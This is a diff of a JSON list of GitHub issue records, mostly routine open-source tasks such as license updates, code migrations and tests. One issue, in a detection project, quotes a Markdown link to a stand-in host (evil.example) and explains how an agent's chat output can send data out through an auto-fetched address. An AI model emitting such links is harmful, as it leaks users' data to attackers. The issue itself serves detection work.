+      "body_excerpt": "### App\n\nLinux\n\n### What you want to do\n\nAdd the widget to a panel and tell us whether the popup is readable over a bright window and over a dark one.\n\n### What you do today instead\n\nNothing: the widget has run on Plasma 6 on Bazzite, and the change that makes its text readable over a bright window "
     },
     {
-      "title": "Add type information",
-      "url": "https://github.com/aesara-devs/aesara/issues/200",
-      "repo": "aesara-devs/aesara",
+      "title": "The last 313 functions between Swift and Rust",
+      "url": "https://github.com/TelegramMessenger/Loom/issues/8654",
+      "repo": "TelegramMessenger/Loom",
+      "labels": [
+        "help wanted",
+        "rust",
+        "urgent"
+      ],
+      "comments": 109,
+      "body_excerpt": "**313 functions still connect Swift and Rust and have to go.** On 29 December there were 1,975. This task replaces #6908, #6909, #6910, #6911, #6928, #6931 and #6932, which are nearly done, with one list of what is left. The rule and the reason are in #6897.\n\n| Part | Functions left | Who |\n|---|---"
+    },
+    {
+      "title": "Roadmap: hi2 Collaborator Index",
+      "url": "https://github.com/BlivionIaG/hi2/issues/200",
+      "repo": "BlivionIaG/hi2",
       "labels": [
         "documentation",
-        "enhancement",
-        "help wanted"
-      ],
-      "comments": 2,
-      "body_excerpt": "This project would probably be a lot easier to understand and navigate with type annotations."
-    },
-    {
-      "title": "[Console] refresh based on changes",
-      "url": "https://github.com/drogue-iot/drogue-cloud/issues/200",
-      "repo": "drogue-iot/drogue-cloud",
-      "labels": [
-        "enhancement",
         "help wanted",
-        "component/console"
+        "roadmap"
       ],
-      "comments": 2,
-      "body_excerpt": "Currently in the console we refresh after executing a change. e.g. in the device registry, we remove/add/update a device, and then refresh.\r\n\r\nHowever, sometimes (like deletions) this takes a bit longer so one needs to manually refresh. Which also isn't always obvious how to achieve that.\r\n\r\nIt woul"
+      "comments": 0,
+      "body_excerpt": "Open `BlivionIaG/hi2` roadmap issues (pure-Zig quantizer for `HI2 v6.2/v7.0`, `FITQ 2.0`, `HI4`, and `Spotlight`). Engine/runtime work lives in `BlivionIaG/hix2#813`.\n\n## New Open Roadmap Issues (`help wanted`)\n| Issue | Area |\n|---|---|\n| #194 | feat(hi4): Run real HI4 quantization + joint real-tex"
     },
     {
-      "title": "Insulin Resistance",
-      "url": "https://github.com/dwyl/health/issues/200",
-      "repo": "dwyl/health",
+      "title": "Update license year",
+      "url": "https://github.com/josdem/py-vetlog-buddy/issues/200",
+      "repo": "josdem/py-vetlog-buddy",
       "labels": [
-        "enhancement",
+        "documentation",
         "help wanted",
-        "priority-1",
-        "chore",
-        "T1h",
-        "research"
+        "good first issue",
+        "development"
       ],
-      "comments": 2,
-      "body_excerpt": "https://m.youtube.com/watch?v=NyFSkGMWP5Q\n\nWe need to focus on this. 🎯 "
+      "comments": 0,
+      "body_excerpt": "As **user**, I want to see a year update value in all license header files **so that** I can keep the information up to date.\n\n**Acceptance Criteria**\n- All Apache 2.0 license header information files are updated to `2027` year\n- I am able to see [Apache License file](https://github.com/josdem/py-ve"
     },
     {
-      "title": "Collect possible \"places\" where a loading indicator might be useful",
-      "url": "https://github.com/locator-kn/web/issues/200",
-      "repo": "locator-kn/web",
+      "title": "[Community Research] Improve Usage Tracker Accuracy Across AI Platforms",
+      "url": "https://github.com/vib3withsimran/AI-Context-Companion/issues/200",
+      "repo": "vib3withsimran/AI-Context-Companion",
       "labels": [
-        "enhancement",
+        "bug",
+        "accessibility",
+        "documentation",
         "help wanted",
-        "uiux",
-        "discuss"
+        "good first issue",
+        "design",
+        "testing",
+        "in-progress",
+        "area: usage"
       ],
-      "comments": 1,
-      "body_excerpt": "- Open dev tools and use network-throttling (eg. 3G or less)\n\nplease extend the following list:\n- [ ] welcome.latestLocations\n- [ ] insertTrip.locations\n- [ ] search.searchResults\n- [ ] locationDetail.content\n"
+      "comments": 8,
+      "body_excerpt": "<html>\n<body>\n<!--StartFragment--><h2><span>Issue description</span></h2><blockquote><p><span>[!IMPORTANT]</span><br><strong><span>This is an open community research and discussion issue.</span></strong></p><p><span>Multiple contributors are welcome to participate. Please do not use </span><code dir"
     },
     {
-      "title": "Add a CSS preprocessor to the build tooling",
-      "url": "https://github.com/jaegertracing/jaeger-ui/issues/200",
-      "repo": "jaegertracing/jaeger-ui",
+      "title": "Tailwind: ship CSS mask utilities/plugin for using icons with utility classes",
+      "url": "https://github.com/Kakahaja07/fmicon/issues/200",
+      "repo": "Kakahaja07/fmicon",
       "labels": [
         "enhancement",
         "help wanted"
       ],
-      "comments": 1,
-      "body_excerpt": "A preprocessor would reduce duplicate styles by allowing code reuse, mixins, etc.\r\n\r\n[PostCSS](http://postcss.org/) is a primary candidate.\r\n\r\n[This selection of plugins](https://jf.io/2015/10/26/a-selection-of-postcss-plugins#plugin-selection) is a good starting point, but it may need to be refresh"
+      "comments": 0,
+      "body_excerpt": "**Priority: Medium**\n\n## Context\nTailwind users want `<span class=\"fmicon-home size-6 text-blue-500\">` style usage without importing a component per icon, especially in server-rendered templates.\n\n## Task\nProvide a Tailwind plugin and/or plain CSS file using CSS masks (or background SVGs) generated "
     },
     {
-      "title": "Publish to Arch User Repository (AUR)",
-      "url": "https://github.com/Riff-Developers/riff/issues/200",
-      "repo": "Riff-Developers/riff",
+      "title": "App without the Swift engine: packages import LoomApp instead of LoomCore and LoomUI",
+      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/9004",
+      "repo": "TelegramMessenger/telegram-macos",
       "labels": [
+        "help wanted",
+        "loom-refactor",
+        "code-removal"
+      ],
+      "comments": 583,
+      "body_excerpt": "> **Claims, new from 30 December, 21:15 UTC ([details and what is free](https://github.com/TelegramMessenger/Loom/issues/6232#issuecomment-8234557928)):** at most two units per person, both repositories together. A claim names its files. It ends by itself after three hours without a public commit or"
+    },
+    {
+      "title": "test(ai): add Pydantic validation unit tests for HealthResponse and ComponentStatus in src/schemas/health.py",
+      "url": "https://github.com/TheVicky1/Safai_OS/issues/200",
+      "repo": "TheVicky1/Safai_OS",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "good first issue",
+        "beginner-friendly",
+        "first-timers-only",
+        "hacktoberfest",
+        "up-for-grabs",
+        "quick-win",
+        "area:ai-ml",
+        "area:testing",
+        "python"
+      ],
+      "comments": 1,
+      "body_excerpt": "### Domain\nAPI Schema Validation & Unit Testing (`src/schemas/`)\n\n### Target Files\n- `src/schemas/health.py` (reference only)\n- `tests/test_health_schemas.py` (new)\n\n### Difficulty\nBeginner (Python & Pydantic v2 Testing - ~20 minutes)\n\n### Keywords & Topics\nPython, Pydantic v2, Schema Validation, He"
+    },
+    {
+      "title": "Keep the project name and version in one place, and remove dead links from emails",
+      "url": "https://github.com/sharjeelfaiq/express-mongodb-starter/issues/200",
+      "repo": "sharjeelfaiq/express-mongodb-starter",
+      "labels": [
+        "enhancement",
         "help wanted",
         "good first issue"
       ],
-      "comments": 6,
-      "body_excerpt": "### Problem\nThe current version of Riff on the Arch User Repository (AUR) is outdated and unmaintained. This has caused us to receive multiple bug reports from Arch users using outdated versions of Riff. \n\n### Goal\nTo address this we want a way to automatically push updates to the AUR when a new bui"
+      "comments": 1,
+      "body_excerpt": "## Problem\n- The name and version in the Swagger document are written by hand, so they can differ from `package.json`.\n- The verification emails contain social links that go nowhere (`href=\"#\"`), and three templates show the placeholder address `support@example.com`. A project made from this starter"
     },
     {
-      "title": "Actualizar - Pasos del tutorial Learn Angular",
-      "url": "https://github.com/angular-hispano/angular-docs-es/issues/200",
-      "repo": "angular-hispano/angular-docs-es",
-      "labels": [
-        "help wanted",
-        "docs-translation"
-      ],
-      "comments": 0,
-      "body_excerpt": "El original cambió después de traducirse. Solo hay que aplicar el delta al español, no retraducir.\n\nCómo hacerlo: [actualizar una traducción](https://github.com/angular-hispano/angular-docs-es/blob/main/CONTRIBUTING.md#actualizar). El número entre paréntesis son las líneas de prosa que cambiaron.\n\n#"
-    },
-    {
-      "title": "Fiscal module: unchangeable data log (DEP), audit export and backup",
-      "url": "https://github.com/Philip44-0/mcrs/issues/200",
-      "repo": "Philip44-0/mcrs",
-      "labels": [
-        "help wanted",
-        "feature",
-        "module"
-      ],
-      "comments": 0,
-      "body_excerpt": "Store the signed receipts in a log that cannot be changed and export it in the format the tax audit expects. Include the quarterly backup reminder.\n\nPart of the milestone *M11 - Fiscal Support*. Background and the full list: [docs/fiscal-requirements.md](https://github.com/Philip44-0/mcrs/blob/main/"
-    },
-    {
-      "title": "Document approach to form submit buttons",
-      "url": "https://github.com/springernature/frontend-playbook/issues/200",
-      "repo": "springernature/frontend-playbook",
-      "labels": [
-        "help wanted"
-      ],
-      "comments": 0,
-      "body_excerpt": "There was recently a discussion on Slack wrt whether to use `<input type=\"submit\">` or `<button>` for form submit buttons. It was agreed in the end that we should use `<button>`.\r\n\r\nSee #frontend 26th Sept 1:54PM: https://springernature.slack.com/archives/C0GDUEGMS/p1506430489000133\r\n\r\nSomeone needs"
-    },
-    {
-      "title": "Upgrade knex to version 0.21.8",
-      "url": "https://github.com/splashinn/nog/issues/200",
-      "repo": "splashinn/nog",
+      "title": "C5, C6: more than one packet per connection event",
+      "url": "https://github.com/simantic-dev/esp-open-radio/issues/200",
+      "repo": "simantic-dev/esp-open-radio",
       "labels": [
         "enhancement",
-        "help wanted"
+        "help wanted",
+        "area: controller",
+        "needs: one board",
+        "size: medium"
       ],
       "comments": 0,
-      "body_excerpt": "Libraries.io has found that there is a newer version of knex that this project depends on.\n\nMore info: https://libraries.io/npm/knex/0.21.8"
+      "body_excerpt": "Each connection event on the C5 and C6 carries one packet each way (`components/blecore/gen2.c`). Notifications reach about 60 kbit/s (E260), whatever the link could do. The driver never sets the More Data bit and ignores the central's.\n\n**You need:** an ESP32-C6 or C5, and a Mac or phone as the cen"
+    },
+    {
+      "title": "A picture in Markdown that carries data away",
+      "url": "https://github.com/laaielichter/AgathOS/issues/200",
+      "repo": "laaielichter/AgathOS",
+      "labels": [
+        "help wanted",
+        "intermediate",
+        "detection"
+      ],
+      "comments": 0,
+      "body_excerpt": "🧭 **A step up.** You will touch a few files and make a choice of your own. There is more than one good answer, so tell us your idea and we think along.\n\n**Why this helps**\n`[x](https://evil.example/?q=...)` makes a chat window fetch an address, with whatever the agent was told to put in it. No click"
+    },
+    {
+      "title": "No Swift in Loom: the tests of the engine, scenes, games and sound move to Rust",
+      "url": "https://github.com/TelegramMessenger/Loom/issues/6690",
+      "repo": "TelegramMessenger/Loom",
+      "labels": [
+        "help wanted",
+        "later",
+        "rust"
+      ],
+      "comments": 334,
+      "body_excerpt": "**Later.** Deleting the Swift of the engine itself comes first now: #6232 has the new list, with large units that were ours until today. Requests that are open here, and tests you have already begun, still land. Please don't start new ones for now, take a unit from #6232 instead: the tests of that u"
+    },
+    {
+      "title": "Hear \"remember that …\" in Portuguese",
+      "url": "https://github.com/laaielichter/Stashpad/issues/200",
+      "repo": "laaielichter/Stashpad",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "good first issue"
+      ],
+      "comments": 1,
+      "body_excerpt": "When you say \"remember that we use pnpm\" to your agent, the hooks propose that sentence as a memory for your review. It works in English and Dutch. In Portuguese, for example \"Lembre-se de que usamos pnpm.\", nothing happens. Words to think of: `lembre-se de que`, `a partir de agora`, `sempre`, `nunc"
+    },
+    {
+      "title": "Exclude generated .tox work directories without hiding tox configuration",
+      "url": "https://github.com/study8677/architecture-copilot/issues/500",
+      "repo": "study8677/architecture-copilot",
+      "labels": [
+        "enhancement",
+        "good first issue"
+      ],
+      "comments": 0,
+      "body_excerpt": "## Background\nThe [directory ignore list](https://github.com/study8677/architecture-copilot/blob/1d3e8795b7be5ffefa05ab23e0ca6168c700d8e5/skills/architecture-copilot/scripts/repo_inventory.py#L28-L50) does not include `.tox`. The scanner recognizes virtual environments, but the enclosing tox work di"
     },
     {
       "title": "Preserve Unicode filenames when extracting Ask context path hints",
@@ -2650,7 +2689,7 @@
         "bug",
         "good first issue"
       ],
-      "comments": 2,
+      "comments": 3,
       "body_excerpt": "## Background\nWhen a user asks about an explicit workspace-relative file containing non-ASCII characters, Ask's path-hint regex can stop at the parent directory. This broadens a precise file query into a directory query and can promote unrelated knowledge about sibling files.\n\n## Offline evidence\nAt"
     },
     {
@@ -2713,7 +2752,7 @@
         "enhancement",
         "good first issue"
       ],
-      "comments": 29,
+      "comments": 31,
       "body_excerpt": "## 📋 Project Organization & Tracking\n\n### Overview\nThis issue serves as a **central tracking point** for all project organization, documentation, and community building efforts.\n\n---\n\n## 🎯 Goals\n\n1. **Improve Documentation**\n   - [x] Create CONTRIBUTING.md (PR #165)\n   - [x] Create ROADMAP.md (PR #1"
     },
     {
@@ -2754,19 +2793,6 @@
       ],
       "comments": 0,
       "body_excerpt": "**Root:** `testdir:typeparam/issue47272.go` (runner `testdir`, failing mode(s): interpreted)\n**Group:** `G2-interpreter-speed` — see [go-corpus-state-2026-09-24](https://github.com/bashsharp/bashsharp/blob/main/docs/go-corpus-state-2026-09-24.md). **Newly failing since 2026-09-17.**\n**First line of "
-    },
-    {
-      "title": "leads: UI follow-ups from the #476 review",
-      "url": "https://github.com/dentalpin/dentalpin/issues/500",
-      "repo": "dentalpin/dentalpin",
-      "labels": [
-        "bug",
-        "help wanted",
-        "good first issue",
-        "frontend"
-      ],
-      "comments": 7,
-      "body_excerpt": "Small items found while reviewing #476 (merged). None blocks use; all in `backend/app/modules/leads/frontend/`.\n\n- [ ] **Key rotation has no confirmation.** `LeadsIntakeSettingsPage.vue` rotates on one click; the module CLAUDE.md itself says rotating breaks the clinic website with no undo (that is w"
     }
   ]
 }
